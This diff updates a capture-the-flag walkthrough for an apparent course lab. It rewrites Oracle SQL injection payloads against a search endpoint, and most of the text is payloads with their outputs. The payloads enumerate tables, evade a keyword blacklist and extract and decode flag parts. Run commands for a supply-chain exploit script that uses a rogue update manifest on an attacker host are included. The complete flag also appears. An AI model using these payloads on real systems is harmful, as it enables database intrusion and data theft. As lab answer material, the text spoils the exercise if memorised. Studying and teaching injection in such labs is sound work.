@@ -8,19 +8,20 @@
 ## 1. Oracle Database Fingerprinting & Detection
 
 ```sql
--- Oracle requires the DUAL pseudo-table for parameterless queries (unlike MySQL/SQL Server)
-' AND 1=1 AND ROWNUM=1 AND '1'='1
-' UNION SELECT NULL FROM DUAL WHERE '1'='1
+-- search.php wraps both LIKE clauses in parentheses, so the breakout is  %')...--
+-- A lone quote only errors ("Search failed"); it confirms the input reaches SQL:
+'
 
--- Retrieve Oracle Database banner and version
-' UNION SELECT NULL,BANNER,NULL FROM V$VERSION WHERE ROWNUM=1 AND '1'='1
+-- Oracle needs the DUAL pseudo-table for constant rows (unlike MySQL/SQL Server).
+-- Retrieve the Oracle Database banner and version:
+zzz%') UNION SELECT NULL,BANNER,NULL FROM V$VERSION WHERE ROWNUM=1--
 
 -- Retrieve current database user
-' UNION SELECT NULL,USER,NULL FROM DUAL WHERE '1'='1
-' UNION SELECT 1,SYS_CONTEXT('USERENV','SESSION_USER'),NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT NULL,USER,NULL FROM DUAL--
+zzz%') UNION SELECT 1,SYS_CONTEXT('USERENV','SESSION_USER'),NULL FROM DUAL--
 
 -- Retrieve database service / container name
-' UNION SELECT 1,ORA_DATABASE_NAME,NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,ORA_DATABASE_NAME,NULL FROM DUAL--
 ```
 
 ---
@@ -29,9 +30,9 @@
 
 ```sql
 -- Incrementally add NULL placeholders until the query succeeds without ORA-01789
-' UNION SELECT NULL FROM DUAL WHERE '1'='1
-' UNION SELECT NULL,NULL FROM DUAL WHERE '1'='1
-' UNION SELECT NULL,NULL,NULL FROM DUAL WHERE '1'='1   -- Target endpoint has exactly 3 columns
+zzz%') UNION SELECT NULL FROM DUAL--
+zzz%') UNION SELECT NULL,NULL FROM DUAL--
+zzz%') UNION SELECT NULL,NULL,NULL FROM DUAL--   -- search.php has exactly 3 columns
 ```
 
 ---
@@ -40,13 +41,13 @@
 
 ```sql
 -- Test if Column 1 accepts NUMBER
-' UNION SELECT 1,NULL,NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,NULL,NULL FROM DUAL--
 
 -- Test if Column 2 accepts VARCHAR2
-' UNION SELECT 1,'test',NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,'test',NULL FROM DUAL--
 
 -- Test if Column 3 accepts VARCHAR2
-' UNION SELECT 1,'test','test2' FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,'test','test2' FROM DUAL--
 ```
 
 ---
@@ -55,12 +56,12 @@
 
 ```sql
 -- Enumerate the first 5 tables via USER_TABLES
-' UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES WHERE ROWNUM<=5 AND '1'='1
+zzz%') UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES WHERE ROWNUM<=5--
 
 -- Enumerate subsequent tables by excluding previously identified tables
-' UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES
+zzz%') UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES
 WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS')
-AND ROWNUM<=5 AND '1'='1
+AND ROWNUM<=10--
 
 -- Target tables of interest for CTF flags and configurations:
 -- FLAGS, AUDIT_LOGS, CONFIG_STORE, ADMIN_SECRETS, FAKE_FLAGS, SYSTEM_HINTS, FLAG_ARCHIVE
@@ -72,12 +73,12 @@ AND ROWNUM<=5 AND '1'='1
 
 ```sql
 -- Enumerate column names and data types for a specific table
-' UNION SELECT 1,column_name,data_type FROM USER_TAB_COLUMNS
-WHERE table_name='FLAGS' AND ROWNUM<=10 AND '1'='1
+zzz%') UNION SELECT 1,column_name,data_type FROM USER_TAB_COLUMNS
+WHERE table_name='FLAGS' AND ROWNUM<=10--
 
 -- Enumerate columns of CONFIG_STORE (Target for Flag 1 Part C and Vulnerability 3)
-' UNION SELECT 1,column_name,data_type FROM USER_TAB_COLUMNS
-WHERE table_name='CONFIG_STORE' AND '1'='1
+zzz%') UNION SELECT 1,column_name,data_type FROM USER_TAB_COLUMNS
+WHERE table_name='CONFIG_STORE'--
 ```
 
 ---
@@ -86,24 +87,24 @@ WHERE table_name='CONFIG_STORE' AND '1'='1
 
 ### Part A – from `FLAGS` table (Hex Encoded)
 ```sql
-' UNION SELECT flag_id,flag_part,flag_code FROM FLAGS
-WHERE is_active=1 AND flag_code='FL1_PART_A' AND ROWNUM=1 AND '1'='1
+zzz%') UNION SELECT flag_id,flag_part,flag_code FROM FLAGS
+WHERE is_active=1 AND flag_code='FL1_PART_A'--
 -- Raw output: 4442533430317B53514C5F
 -- Decoding:   hex_decode("4442533430317B53514C5F") → "DBS401{SQL_"
 ```
 
 ### Part B – from `AUDIT_LOGS` table (Reversed String in JSON)
 ```sql
-' UNION SELECT log_id,metadata_note,action FROM AUDIT_LOGS
-WHERE action='SYSTEM_AUDIT_CHECK' AND ROWNUM=1 AND '1'='1
+zzz%') UNION SELECT log_id,metadata_note,action FROM AUDIT_LOGS
+WHERE action='SYSTEM_AUDIT_CHECK'--
 -- Raw output: {"fragment":"_n01tc3jn1","note":"reverse_for_context",...}
 -- Decoding:   reverse("_n01tc3jn1") → "1nj3ct10n_"
 ```
 
 ### Part C – from `CONFIG_STORE` table (Base64 Encoded)
 ```sql
-' UNION SELECT 1,config_value,config_key FROM CONFIG_STORE
-WHERE config_key='sys_alpha_marker' AND '1'='1
+zzz%') UNION SELECT 1,config_value,config_key FROM CONFIG_STORE
+WHERE config_key='sys_alpha_marker'--
 -- Raw output: MHI0Y2wzIX0=
 -- Decoding:   base64_decode("MHI0Y2wzIX0=") → "0r4cl3!}"
 ```
@@ -123,21 +124,18 @@ FLAG 1: DBS401{SQL_1nj3ct10n_0r4cl3!}
 
 ### Locate `update_url` in `CONFIG_STORE` (is_public=0)
 ```sql
--- Enumerate non-public system configurations
-' UNION SELECT 1,config_key,config_value FROM CONFIG_STORE
-WHERE is_public=0 AND ROWNUM<=5 AND '1'='1
-
--- Retrieve specific update manifest URL
-' UNION SELECT 1,config_value,config_key FROM CONFIG_STORE
-WHERE config_key='update_url' AND '1'='1
--- Result: http://127.0.0.1:8081/manifest.json
+-- Enumerate the non-public rows (update_url is one of them). The blacklist
+-- rejects the word UPDATE, so do not name update_url directly:
+zzz%') UNION SELECT 1,config_key,config_value FROM CONFIG_STORE
+WHERE is_public=0 AND ROWNUM<=5--
+-- update_url -> http://127.0.0.1:8081/manifest.json
 ```
 
 ### Identify Current Application Version
 ```sql
-' UNION SELECT 1,config_value,config_key FROM CONFIG_STORE
-WHERE config_key='app_version' AND '1'='1
--- Result: 3.1.0 (Malicious manifest must supply version > 3.1.0, e.g. 9.9.9)
+zzz%') UNION SELECT 1,config_value,config_key FROM CONFIG_STORE
+WHERE config_key='app_version'--
+-- Result: 3.1.0 (the rogue manifest must supply a higher version, e.g. 9.9.9)
 ```
 
 ---
@@ -190,7 +188,7 @@ zzz' UNION SELECT secret_flag FROM PLSQL_VAULT WHERE label='CHALLENGE_4'--
 
 ```sql
 -- String concatenation (Oracle uses '||', not CONCAT() like MySQL)
-' UNION SELECT 1,'hello'||'world',NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,'hello'||'world',NULL FROM DUAL--
 
 -- ASCII character conversion
 CHR(68) = 'D', CHR(66) = 'B', CHR(83) = 'S'
@@ -254,7 +252,10 @@ python3 tools/decode_helper.py --b64 MHI0Y2wzIX0=
 python3 tools/decode_helper.py --rev '_n01tc3jn1'
 
 # Automated exploit for Vulnerability 3 (Supply Chain)
+# VM (target on port 80; attacker manifest served locally on 9000):
 python3 tools/exploit_flag3_local.py --target-host 127.0.0.1 --target-port 80
+# Docker (portal on 8080; reach the host manifest via host.docker.internal):
+python3 tools/exploit_flag3_local.py --target-port 8080 --attacker-host host.docker.internal
 ```
 
 ---
